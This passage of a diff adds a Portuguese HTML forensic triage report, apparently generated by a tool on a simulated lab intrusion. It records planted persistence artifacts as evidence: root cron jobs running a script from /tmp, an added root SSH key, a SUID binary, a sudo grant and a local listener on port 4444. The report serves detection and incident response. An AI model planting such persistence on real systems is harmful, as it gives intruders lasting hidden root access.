+Firefox de labtriagem | https://triagem-lab.example.com/ferramenta-lab.exe -&gt; /home/labtriagem/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-11 18:50:01Z</pre>
+  </div>
+</details>
+
+<details class="achado" data-sev="baixa" style="--c:var(--baixa)" >
+  <summary><span class="sev">baixa</span><h3>Scripts alterados na pasta do site nos últimos 7 dias (1)</h3>
+    <span class="tag"><a href="https://attack.mitre.org/techniques/T1505/003/" target="_blank" rel="noopener">T1505.003</a> · 2026-12-11 18:50:01 UTC</span></summary>
+  <div class="corpo">
+    <div class="lbl">O que significa</div><div>Arquivos executáveis pelo servidor web (PHP, ASP.NET, JSP e semelhantes) foram criados ou alterados pouco antes da coleta. Um webshell é exatamente isso: um script pequeno deixado na pasta do site para dar comandos pelo navegador. Publicações legítimas do site também aparecem aqui.</div>
+    <div class="lbl">O que fazer</div><div>Compare a lista com a última publicação conhecida do site. Para os arquivos que ninguém reconhece, preserve uma cópia, consulte o hash e procure as requisições a eles nos logs do servidor web.</div>
+    
+    <div class="lbl">Evidências</div>
+    <pre><b>arquivos/web.csv</b>
+/var/www/html/triagem-lab.php | modificado em 2026-12-11 18:50:01Z | 58 bytes | sha256 71af1901989f9e4fa7a97c15bd788f592c8782f3f826586b15891491ffb7facf</pre>
+  </div>
+</details>
+
+</section>
+
+
+<details class="card" id="aceitos"><summary><b>Achados aceitos pela equipe (1)</b>: já investigados e considerados legítimos; não entram na nota de risco</summary>
+<p class="ajuda">Vieram do arquivo de exceções informado na análise. Confira se o motivo ainda vale: uma exceção antiga pode esconder um ataque novo.</p>
+<div class="tabela"><table><thead><tr><th>Severidade</th><th>Achado</th><th>Motivo</th><th>Quem decidiu</th><th>Validade</th></tr></thead><tbody>
+<tr><td><span class="sev alta">alta</span></td><td class="d">Cron executa arquivo de diretório temporário: triagem-lab-script<br><code>lnx.persistencia.cron_caminho</code><br><span class="ajuda">arquivos/etc/cron.d/triagem-lab-script: 0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh</span></td><td>Script do laboratório, chamado LAB-1</td><td>Laboratório</td><td>2099-12-31</td></tr>
+</tbody></table></div></details>
+
+
+
+
+<section class="card longa" id="mudancas"><h2>O que mudou desde a linha de base (12)</h2>
+<p class="ajuda">Linha de base: srv-web01, coletada em 2026-12-11 18:49:58 UTC (caso BASE-2027). "Novo" é o que apareceu depois; "removido" é o que existia e sumiu.</p>
+<input type="search" placeholder="Filtrar mudanças…" data-alvo="tmud">
+<div class="tabela"><table id="tmud"><thead><tr><th>Peso</th><th>Categoria</th><th>Tipo</th><th>Item</th><th>Arquivo</th></tr></thead><tbody>
+<tr><td><span class="sev alta">alta</span></td><td>Arquivos de inicialização do shell</td><td>novo</td><td class="d">/home/labtriagem/.bashrc (sha256 342099da4dd2)</td><td>arquivos/home/labtriagem/.bashrc</td></tr><tr><td><span class="sev alta">alta</span></td><td>Arquivos de inicialização do shell</td><td>novo</td><td class="d">/home/labtriagem/.profile (sha256 28b4a453b68d)</td><td>arquivos/home/labtriagem/.profile</td></tr><tr><td><span class="sev alta">alta</span></td><td>Binários SUID/SGID</td><td>novo</td><td class="d">/var/tmp/triagem-lab-suid</td><td>arquivos/suid_sgid.txt</td></tr><tr><td><span class="sev alta">alta</span></td><td>Chaves SSH autorizadas</td><td>novo</td><td class="d">/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… TRIAGEM-LAB-cenario-L3</td><td>arquivos/root/.ssh/authorized_keys</td></tr><tr><td><span class="sev alta">alta</span></td><td>Entradas de cron</td><td>novo</td><td class="d">/etc/cron.d/triagem-lab-script: 0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</td><td>arquivos/etc/cron.d/triagem-lab-script</td></tr><tr><td><span class="sev alta">alta</span></td><td>Entradas de cron</td><td>novo</td><td class="d">/etc/cron.d/triagem-lab-script: 0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh</td><td>arquivos/etc/cron.d/triagem-lab-script</td></tr><tr><td><span class="sev alta">alta</span></td><td>Entradas de cron</td><td>novo</td><td class="d">/etc/cron.d/triagem-lab: */30 * * * * root /bin/true triagem-lab-cron</td><td>arquivos/etc/cron.d/triagem-lab</td></tr><tr><td><span class="sev alta">alta</span></td><td>Grupos privilegiados</td><td>novo</td><td class="d">sudo: labtriagem</td><td>arquivos/etc/group</td></tr><tr><td><span class="sev media">média</span></td><td>Contas com shell</td><td>novo</td><td class="d">labtriagem (uid 1001, /bin/bash)</td><td>arquivos/etc/passwd</td></tr><tr><td><span class="sev media">média</span></td><td>Executáveis em pastas temporárias</td><td>novo</td><td class="d">/tmp/.triagem-lab/payload.sh | 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</td><td>arquivos/temporarios.csv</td></tr><tr><td><span class="sev media">média</span></td><td>Portas em escuta</td><td>novo</td><td class="d">tcp 127.0.0.1:4444 | /usr/bin/python3.12</td><td>rede/conexoes_proc.csv</td></tr><tr><td><span class="sev baixa">baixa</span></td><td>Executáveis de processos</td><td>novo</td><td class="d">/usr/bin/python3.12</td><td>processos/processos_proc.csv</td></tr>
+</tbody></table></div></section>
+
+
+
+
+<section class="card" id="linux"><h2>Sessões, auditoria e contêineres</h2>
+<p class="ajuda">Lido dos registros binários de sessão (wtmp e btmp), do log do auditd e do inventário do Docker. 0 login(s) e 0 tentativa(s) com falha estão em sessoes.csv. Os logins e os comandos suspeitos também entram na linha do tempo. A coleta traz o arquivo arquivos/bodyfile.txt, com as datas dos arquivos de sistema no formato do Sleuth Kit: <code>mactime -b bodyfile.txt -d</code> gera a linha do tempo do sistema de arquivos.</p>
+</section>
+
+<section class="card longa" id="downloads"><h2>Navegadores: 1 download(s) e 3 visita(s)</h2>
+<p class="ajuda">Lido do histórico de 1 perfil(is) de navegador (Chrome, Edge e derivados do Chromium; Firefox). O hash SHA-256 só existe nos navegadores baseados no Chromium. As visitas estão em navegacao.csv e, as mais recentes, na linha do tempo.</p>
+<input type="search" data-alvo="tdown" placeholder="Filtrar downloads (ex.: .exe, nome do site, usuário)…">
+<div class="tabela"><table id="tdown"><thead><tr><th style="width:150px">Início (UTC)</th><th>Navegador</th><th>Usuário</th><th>URL</th><th>Arquivo gravado</th><th>Tamanho</th><th>Estado</th></tr></thead><tbody>
+<tr><td>2026-12-11 18:50:01</td><td>Firefox</td><td>labtriagem</td><td class="d">https://triagem-lab.example.com/ferramenta-lab.exe</td><td class="d">/home/labtriagem/Downloads/ferramenta-lab.sh</td><td>4096</td><td>concluído</td></tr>
+</tbody></table></div></section>
+
+<section class="card longa" id="linha"><h2>Linha do tempo (<span id="lt-total">44</span> eventos)</h2>
+<p class="ajuda">Horários em UTC. Reúne processos, eventos do sistema, execuções (Prefetch, BAM, UserAssist, Amcache), detecções Sigma, dispositivos USB, arquivos abertos (atalhos e Jump Lists), criações e exclusões do diário USN, navegação e downloads, arquivos e achados. O gráfico mostra a quantidade de eventos por período (em laranja, os destaques); clique numa barra para ver só aquele período.</p>
+<div id="lt-hist" class="hist" title="clique para filtrar o período"></div><div class="eixo"><span id="lt-ini"></span><span id="lt-per"></span><span id="lt-fim"></span></div>
+<div class="chips" id="lt-fontes"></div>
+<input type="search" id="lt-busca" placeholder="Filtrar linha do tempo (ex.: powershell, 4625, mimikatz, nome do usuário)…">
+<label class="ajuda"><input type="checkbox" id="sodest"> só destaques</label> <button id="lt-limpa" style="display:none">limpar período</button> <span class="ajuda" id="lt-cont"></span>
+<div class="tabela"><table id="tlinha"><thead><tr><th style="width:12px"></th><th style="width:150px">Horário (UTC)</th><th>Fonte</th><th>Tipo</th><th>Descrição</th></tr></thead><tbody></tbody></table></div>
+<button id="lt-mais" style="display:none;margin-top:8px">mostrar mais</button>
+<noscript><p>Ative o JavaScript para navegar pela linha do tempo, ou abra linha_do_tempo.csv.</p></noscript>
+<script type="application/json" id="lt-dados">[{"t":"2022-08-02 15:34:43","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/nsswitch.conf","a":"arquivos/etc/nsswitch.conf"},{"t":"2024-02-05 02:31:16","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.daily/dpkg","a":"arquivos/etc/cron.daily/dpkg"},{"t":"2024-03-22 10:11:44","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.daily/apt-compat","a":"arquivos/etc/cron.daily/apt-compat"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/crontab","a":"arquivos/etc/crontab"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/.placeholder","a":"arquivos/etc/cron.d/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.hourly/.placeholder","a":"arquivos/etc/cron.hourly/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.daily/.placeholder","a":"arquivos/etc/cron.daily/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.weekly/.placeholder","a":"arquivos/etc/cron.weekly/.placeholder"},{"t":"2024-03-31 00:06:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.monthly/.placeholder","a":"arquivos/etc/cron.monthly/.placeholder"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/bash.bashrc","a":"arquivos/etc/bash.bashrc"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labtriagem/.bashrc","a":"arquivos/home/labtriagem/.bashrc"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/ubuntu/.bashrc","a":"arquivos/home/ubuntu/.bashrc"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labtriagem/.profile","a":"arquivos/home/labtriagem/.profile"},{"t":"2024-03-31 08:41:03","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/ubuntu/.profile","a":"arquivos/home/ubuntu/.profile"},{"t":"2024-04-08 14:38:40","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/e2scrub_all","a":"arquivos/etc/cron.d/e2scrub_all"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/profile","a":"arquivos/etc/profile"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/profile.d/01-locale-fix.sh","a":"arquivos/etc/profile.d/01-locale-fix.sh"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/root/.bashrc","a":"arquivos/root/.bashrc"},{"t":"2024-04-22 13:04:27","f":"arquivos","ti":"arquivo coletado modificado","d":"/root/.profile","a":"arquivos/root/.profile"},{"t":"2026-09-06 14:29:43","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/os-release","a":"arquivos/etc/os-release"},{"t":"2026-10-15 15:58:12","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/systemd/system/dbus-org.freedesktop.resolve1.service","a":"arquivos/etc/systemd/system/dbus-org.freedesktop.resolve1.service"},{"t":"2026-10-15 15:58:12","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/systemd/system/dbus-org.freedesktop.timesync1.service","a":"arquivos/etc/systemd/system/dbus-org.freedesktop.timesync1.service"},{"t":"2026-11-20 14:03:06","f":"arquivos","ti":"arquivo coletado modificado","d":"/var/log/wtmp","a":"arquivos/var/log/wtmp"},{"t":"2026-11-20 14:03:06","f":"arquivos","ti":"arquivo coletado modificado","d":"/var/log/btmp","a":"arquivos/var/log/btmp"},{"t":"2026-12-11 18:40:01","f":"navegador","ti":"página visitada","d":"https://www.example.org/ Exemplo (Firefox de labtriagem)","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:49:27","f":"processos","ti":"início de processo","d":"bash (PID 1) bash /src/rodar.sh","a":"processos/processos_proc.csv"},{"t":"2026-12-11 18:49:28","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/hosts","a":"arquivos/etc/hosts"},{"t":"2026-12-11 18:49:28","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/resolv.conf","a":"arquivos/etc/resolv.conf"},{"t":"2026-12-11 18:49:31","f":"navegador","ti":"página visitada","d":"https://triagem-lab.example.com/baixar TRIAGEM-LAB baixar ferramenta (Firefox de labtriagem)","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:49:58","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/triagem-lab","a":"arquivos/etc/cron.d/triagem-lab"},{"t":"2026-12-11 18:49:58","f":"arquivos","ti":"arquivo coletado modificado","d":"/root/.ssh/authorized_keys","a":"arquivos/root/.ssh/authorized_keys"},{"t":"2026-12-11 18:49:59","f":"processos","ti":"início de processo","d":"python3 (PID 2631) python3 -m http.server 4444 --bind 127.0.0.1","a":"processos/processos_proc.csv"},{"t":"2026-12-11 18:50:00","f":"processos","ti":"início de processo","d":"triagem (PID 2713) triagem coletar -caso INC-2027-001 -responsavel Ana Souza -obs Alerta do monitoramento: conexao de saida suspeita -perfil completo -saida coletas -base coletas/srv-web01_BASE-2027_20261211T184958Z.zip -chave chaves/assinatura/triagem_chave_privada.pem -regras repo/docs/exemplos/regras -amostras chaves/cifragem/triagem_cifra_chave_publica.txt","a":"processos/processos_proc.csv"},{"t":"2026-12-11 18:50:00","f":"pastas temporárias","ti":"arquivo modificado","d":"/tmp/.triagem-lab/payload.sh","a":"arquivos/temporarios.csv"},{"t":"2026-12-11 18:50:00","f":"pastas temporárias","ti":"arquivo modificado","d":"/var/tmp/triagem-lab-suid","a":"arquivos/temporarios.csv"},{"t":"2026-12-11 18:50:00","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/passwd","a":"arquivos/etc/passwd"},{"t":"2026-12-11 18:50:00","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/group","a":"arquivos/etc/group"},{"t":"2026-12-11 18:50:01","f":"achado","ti":"achado crítica","d":"Script chamado pelo cron contém comando suspeito: /usr/local/bin/triagem-lab-atualiza.sh","a":"persistencia/cron_alvos.jsonl","n":"crítica","x":true},{"t":"2026-12-11 18:50:01","f":"navegador","ti":"página visitada","d":"https://triagem-lab.example.com/ferramenta-lab.exe ferramenta-lab.exe (Firefox de labtriagem)","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:50:01","f":"navegador","ti":"download","d":"https://triagem-lab.example.com/ferramenta-lab.exe -\u003e /home/labtriagem/Downloads/ferramenta-lab.sh (Firefox de labtriagem, concluído)","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:50:01","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"},{"t":"2026-12-11 18:50:01","f":"arquivos","ti":"arquivo coletado modificado","d":"/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite-wal","a":"arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite-wal"},{"t":"2026-12-11 18:50:01","f":"arquivos","ti":"arquivo coletado modificado","d":"/etc/cron.d/triagem-lab-script","a":"arquivos/etc/cron.d/triagem-lab-script"},{"t":"2026-12-11 18:50:01","f":"triagem-forense","ti":"início da coleta","d":"caso INC-2027-001 por Ana Souza","a":"manifesto.json"}]</script>
+</section>
+
+<section class="card" id="coleta"><h2>Dados da coleta</h2><div class="grid">
+<div><span>Caso</span>INC-2027-001</div><div><span>Responsável</span>Ana Souza</div>
+<div><span>Equipamento</span>srv-web01 (linux/amd64)</div><div><span>Executado como</span>root (administrador)</div>
+<div><span>Perfil</span>completo</div><div><span>Duração</span>0s</div>
+<div><span>Ferramenta da coleta</span>triagem-forense v1.0.0-dev</div><div><span>Pacote analisado</span>srv-web01_INC-2027-001_20261211T185001Z.zip</div>
+<div style="grid-column:1/-1"><span>SHA-256 da ferramenta</span><code>0b01fe92a15207211d80556f200f718bedb36a22bb3113ed62af528d88b70498</code></div>
+</div>
+
+
+</section>
+</main>
+<div class="escala"></div>
+<footer>Gerado por triagem-forense v1.0.0-dev em 2026-12-11 18:50:01 UTC · Análise automática para triagem; confirme os achados antes de tomar decisões definitivas.</footer>
+<script>
+(function(){
+  var ativos={};
+  document.querySelectorAll('#filtros button').forEach(function(b){b.onclick=function(){
+    var s=b.dataset.sev;ativos[s]=!ativos[s];b.classList.toggle('on',ativos[s]);
+    var algum=Object.keys(ativos).some(function(k){return ativos[k]});
+    document.querySelectorAll('details.achado').forEach(function(d){d.style.display=(!algum||ativos[d.dataset.sev])?'':'none'});
+  }});
+  function filtra(inp){var q=inp.value.toLowerCase(),t=document.getElementById(inp.dataset.alvo);
+    t.querySelectorAll('tbody tr').forEach(function(tr){tr.style.display=(!q||tr.textContent.toLowerCase().indexOf(q)>=0)?'':'none'})}
+  document.querySelectorAll('input[type=search][data-alvo]').forEach(function(i){i.oninput=function(){filtra(i)}});
+})();
+(function(){
+  var ev=JSON.parse(document.getElementById('lt-dados').textContent||'[]');if(!ev.length)return;
+  var $=function(id){return document.getElementById(id)};
+  var cores={'crítica':'var(--critica)','alta':'var(--alta)','média':'var(--media)','baixa':'var(--baixa)','info':'var(--info)'};
+  var ms=ev.map(function(e){return Date.parse(e.t.replace(' ','T')+'Z')});
+  var ini=Math.min.apply(null,ms),fim=Math.max.apply(null,ms),span=Math.max(fim-ini,1);
+  var H=3600e3,D=24*H,passo=span<=3*D?H:(span<=120*D?D:7*D),nb=Math.min(Math.floor(span/passo)+1,400);
+  if(nb===400)passo=Math.ceil(span/399);
+  var fontes={},ativas={},per=null,q='',so=false,lim=500;
+  ev.forEach(function(e){fontes[e.f]=(fontes[e.f]||0)+1});
+  Object.keys(fontes).sort().forEach(function(f){ativas[f]=true;var l=document.createElement('label');
+    l.innerHTML='<input type="checkbox" checked>'+f.replace(/[<&]/g,'')+' ('+fontes[f]+')';l.firstChild.onchange=function(){ativas[f]=this.checked;lim=500;desenha()};$('lt-fontes').appendChild(l)});
+  function passa(e,i,semPer){if(!ativas[e.f])return false;if(so&&!e.x)return false;if(!semPer&&per&&(ms[i]<per[0]||ms[i]>=per[1]))return false;
+    if(q){var s=(e.t+' '+e.f+' '+e.ti+' '+e.d+' '+(e.a||'')).toLowerCase();if(s.indexOf(q)<0)return false}return true}
+  function fmt(t){return new Date(t).toISOString().slice(0,passo<D?16:10).replace('T',' ')}
+  function hist(){var tot=new Array(nb).fill(0),dst=new Array(nb).fill(0),mx=1;
+    ev.forEach(function(e,i){if(!passa(e,i,true))return;var b=Math.floor((ms[i]-ini)/passo);tot[b]++;if(e.x)dst[b]++;});
+    tot.forEach(function(v){if(v>mx)mx=v});var h=$('lt-hist');h.innerHTML='';
+    tot.forEach(function(v,b){var d=document.createElement('div'),a=ini+b*passo;d.style.height=(v?Math.max(3,90*v/mx):0)+'px';
+      d.title=fmt(a)+': '+v+' evento(s)'+(dst[b]?', '+dst[b]+' destaque(s)':'');if(dst[b]){var k=document.createElement('i');k.style.height=(100*dst[b]/v)+'%';d.appendChild(k)}
+      if(per&&per[0]===a)d.className='sel';d.onclick=function(){per=[a,a+passo];lim=500;$('lt-limpa').style.display='';desenha()};h.appendChild(d)});
+    $('lt-ini').textContent=fmt(ini);$('lt-fim').textContent=fmt(fim);$('lt-per').textContent=per?('período: '+fmt(per[0])):''}
+  function desenha(){hist();var tb=document.querySelector('#tlinha tbody'),html=[],n=0,m=0;
+    ev.forEach(function(e,i){if(!passa(e,i))return;m++;if(n>=lim)return;n++;
+      var c=e.n?'<span style="background:'+(cores[e.n]||'var(--info)')+'" title="'+e.n+'"></span>':'';
+      html.push('<tr'+(e.x?' class="dest"':'')+'><td class="n">'+c+'</td><td>'+e.t+'</td><td>'+esc(e.f)+'</td><td>'+esc(e.ti)+'</td><td class="d">'+esc(e.d)+(e.a?'<br><small style="color:var(--mut)">'+esc(e.a)+'</small>':'')+'</td></tr>')});
+    tb.innerHTML=html.join('');$('lt-cont').textContent=m+' evento(s) no filtro'+(m>n?', mostrando '+n:'');$('lt-mais').style.display=m>n?'':'none'}
+  function esc(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;')}
+  var tmr;$('lt-busca').oninput=function(){var v=this.value.toLowerCase();clearTimeout(tmr);tmr=setTimeout(function(){q=v;lim=500;desenha()},150)};
+  $('sodest').onchange=function(){so=this.checked;lim=500;desenha()};
+  $('lt-limpa').onclick=function(){per=null;this.style.display='none';desenha()};
+  $('lt-mais').onclick=function(){lim+=1000;desenha()};
+  desenha();
+})();
+</script>
+</body></html>
